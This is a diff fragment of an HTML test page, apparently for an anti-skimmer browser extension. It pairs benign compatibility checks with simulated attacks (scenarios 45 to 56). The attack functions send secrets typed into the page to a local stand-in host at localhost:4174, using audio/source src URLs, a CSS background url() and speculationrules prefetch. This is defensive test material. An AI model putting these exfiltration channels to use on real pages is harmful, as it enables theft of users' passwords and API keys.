+      src.src = '/__ext__/icons/icon16.png';
+      const okProp = a.getAttribute('src') === '/__ext__/icons/icon16.png' &&
+        src.getAttribute('src') === '/__ext__/icons/icon16.png';
+      await wait(60);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s55', 'clean', okProp && after === before, okProp ? '同站 audio/source .src 正常' : '媒體屬性異常');
+    }
+
+    async function runS55Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const secret = document.getElementById('s55-pass').value;
+      const a = document.createElement('audio');
+      a.src = 'http://localhost:4174/sfx.mp3?p=' + encodeURIComponent(secret);
+      const src = document.createElement('source');
+      src.src = 'http://localhost:4174/vid.webm?p=' + encodeURIComponent(secret);
+      await wait(120);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const blocked = !a.getAttribute('src') && !src.getAttribute('src');
+      const ok = blocked && after !== before;
+      updateCard('s55', 'atk', ok, ok ? '已阻斷 audio/source .src 跨站外洩' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 56. Jira / ServiceNow before() & insertAdjacentElement()
+    async function runS56Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const anchor = document.getElementById('s56-anchor');
+      const note = document.createElement('span');
+      note.textContent = '[TICKET-56] ';
+      const badge = document.createElement('span');
+      badge.textContent = ' [OK]';
+      anchor.before(note);
+      anchor.insertAdjacentElement('afterend', badge);
+      const mounted = note.isConnected && badge.isConnected;
+      note.remove();
+      badge.remove();
+      await wait(60);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s56', 'clean', mounted && after === before, mounted ? 'before／insertAdjacentElement 正常' : 'DOM 插入異常');
+    }
+
+    async function runS56Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const secret = document.getElementById('s56-api').value;
+      const anchor = document.getElementById('s56-anchor');
+
+      const st = document.createElement('style');
+      st.textContent = `.j56 { background: url("http://localhost:4174/jira.gif?k=${encodeURIComponent(secret)}"); }`;
+      anchor.before(st);
+      const styleNeutralized = st.textContent === '';
+      st.remove();
+
+      const sp = document.createElement('script');
+      sp.type = 'speculationrules';
+      sp.textContent = JSON.stringify({
+        prefetch: [{ source: 'list', urls: [`http://localhost:4174/sp56?k=${encodeURIComponent(secret)}`] }]
+      });
+      anchor.insertAdjacentElement('afterend', sp);
+      const specNeutralized = sp.type !== 'speculationrules' || !sp.isConnected;
+      if (sp.isConnected) sp.remove();
+
+      await wait(120);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = styleNeutralized && specNeutralized && after !== before;
+      updateCard(
+        's56',
+        'atk',
+        ok,
+        ok ? '已中和 before/insertAdjacentElement 惡意樣式與預載' : `st=${styleNeutralized} sp=${specNeutralized}`
+      );
+    }
+
+    document.getElementById('btn-s45-clean').addEventListener('click', runS45Clean);
+    document.getElementById('btn-s45-atk').addEventListener('click', runS45Atk);
+    document.getElementById('btn-s46-clean').addEventListener('click', runS46Clean);
+    document.getElementById('btn-s46-atk').addEventListener('click', runS46Atk);
+    document.getElementById('btn-s47-clean').addEventListener('click', runS47Clean);
+    document.getElementById('btn-s47-atk').addEventListener('click', runS47Atk);
+    document.getElementById('btn-s48-clean').addEventListener('click', runS48Clean);
+    document.getElementById('btn-s48-atk').addEventListener('click', runS48Atk);
+    document.getElementById('btn-s49-clean').addEventListener('click', runS49Clean);
+    document.getElementById('btn-s49-atk').addEventListener('click', runS49Atk);
+    document.getElementById('btn-s50-clean').addEventListener('click', runS50Clean);
+    document.getElementById('btn-s50-atk').addEventListener('click', runS50Atk);
+    document.getElementById('btn-s51-clean').addEventListener('click', runS51Clean);
+    document.getElementById('btn-s51-atk').addEventListener('click', runS51Atk);
+    document.getElementById('btn-s52-clean').addEventListener('click', runS52Clean);
+    document.getElementById('btn-s52-atk').addEventListener('click', runS52Atk);
+    document.getElementById('btn-s53-clean').addEventListener('click', runS53Clean);
+    document.getElementById('btn-s53-atk').addEventListener('click', runS53Atk);
+    document.getElementById('btn-s54-clean').addEventListener('click', runS54Clean);
+    document.getElementById('btn-s54-atk').addEventListener('click', runS54Atk);
+    document.getElementById('btn-s55-clean').addEventListener('click', runS55Clean);
+    document.getElementById('btn-s55-atk').addEventListener('click', runS55Atk);
+    document.getElementById('btn-s56-clean').addEventListener('click', runS56Clean);
+    document.getElementById('btn-s56-atk').addEventListener('click', runS56Atk);
+
+    document.getElementById('btn-run-all-wave5').addEventListener('click', async () => {
+      // Phase 1: Run all 12 clean compatibility tests FIRST (start with s53 right inside the trusted button click tick!)
+      const cleanFns = [
+        runS53Clean,
+        runS45Clean,
+        runS46Clean,
+        runS47Clean,
+        runS48Clean,
+        runS49Clean,
+        runS50Clean,
+        runS51Clean,
+        runS52Clean,
+        runS54Clean,
+        runS55Clean,
+        runS56Clean
+      ];
+      for (const fn of cleanFns) {
+        await fn();
+        await wait(25);
+      }
+
+      // Phase 2: Run all 12 compromise / attack tests
+      const atkFns = [
+        runS45Atk,
+        runS46Atk,
+        runS47Atk,
+        runS48Atk,
+        runS49Atk,
+        runS50Atk,
+        runS51Atk,
+        runS52Atk,
+        runS53Atk,
+        runS54Atk,
+        runS55Atk,
+        runS56Atk
+      ];
+      for (const fn of atkFns) {
+        await fn();
+        await resetSensitiveWindow();
+      }
+    });
+  </script>
+</body>
+</html>
